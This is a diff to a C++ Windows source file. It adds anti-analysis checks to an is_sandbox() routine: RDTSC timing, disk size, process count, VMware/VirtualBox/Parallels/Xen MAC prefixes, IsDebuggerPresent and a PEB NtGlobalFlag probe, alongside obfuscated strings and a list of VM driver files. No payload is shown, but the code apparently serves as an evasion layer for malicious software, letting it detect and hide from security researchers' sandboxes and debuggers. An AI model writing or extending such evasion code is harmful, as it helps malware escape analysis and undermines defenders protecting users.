@@ -2,11 +2,59 @@
 #include "xstr.hpp"
 #include <windows.h>
 #include <shlobj.h>
+#include <tlhelp32.h>
 #include <filesystem>
 #include <intrin.h>
 #include <string>
 
 namespace fs = std::filesystem;
+
+static bool check_rdtsc_timing() {
+    ULONGLONG t1 = __rdtsc();
+    Sleep(1);
+    ULONGLONG t2 = __rdtsc();
+    return (t2 - t1) < 100000ULL;
+}
+
+static bool check_disk_total() {
+    ULARGE_INTEGER total{};
+    GetDiskFreeSpaceExA(XS("C:\\").c_str(), nullptr, &total, nullptr);
+    return total.QuadPart < (60ULL * 1024 * 1024 * 1024);
+}
+
+static bool check_process_count() {
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE) return false;
+    PROCESSENTRY32 pe; pe.dwSize = sizeof(pe);
+    int count = 0;
+    if (Process32First(snap, &pe)) do { count++; } while (Process32Next(snap, &pe));
+    CloseHandle(snap);
+    return count < 25;
+}
+
+static bool check_mac_vendor() {
+    // Adresses MAC de VM connues (3 premiers octets)
+    const BYTE vm_macs[][3] = {
+        {0x00,0x0C,0x29}, // VMware
+        {0x00,0x50,0x56}, // VMware
+        {0x08,0x00,0x27}, // VirtualBox
+        {0x00,0x1C,0x42}, // Parallels
+        {0x00,0x16,0x3E}, // Xen
+    };
+    IP_ADAPTER_INFO buf[8]; DWORD sz = sizeof(buf);
+    if (GetAdaptersInfo(buf, &sz) != NO_ERROR) return false;
+    for (auto& vm : vm_macs)
+        if (memcmp(buf[0].Address, vm, 3) == 0) return true;
+    return false;
+}
+
+static bool check_debugger_timing() {
+    // IsDebuggerPresent standard
+    if (IsDebuggerPresent()) return true;
+    // NtGlobalFlag check (0x70 si debuggué)
+    auto* peb = reinterpret_cast<BYTE*>(__readgsqword(0x60));
+    return *(DWORD*)(peb + 0xBC) == 0x70;
+}
 
 bool is_sandbox() {
     SYSTEM_INFO si{}; GetSystemInfo(&si);
@@ -21,6 +69,12 @@ bool is_sandbox() {
     ULARGE_INTEGER free_b{};
     GetDiskFreeSpaceExA(XS("C:\\").c_str(), nullptr, nullptr, &free_b);
     if (free_b.QuadPart < 50ULL * 1024 * 1024 * 1024) return true;
+
+    if (check_disk_total())     return true;
+    if (check_rdtsc_timing())   return true;
+    if (check_process_count())  return true;
+    if (check_mac_vendor())     return true;
+    if (check_debugger_timing()) return true;
 
     const char* vm_files[] = {
         "C:\\windows\\System32\\drivers\\vmmouse.sys",
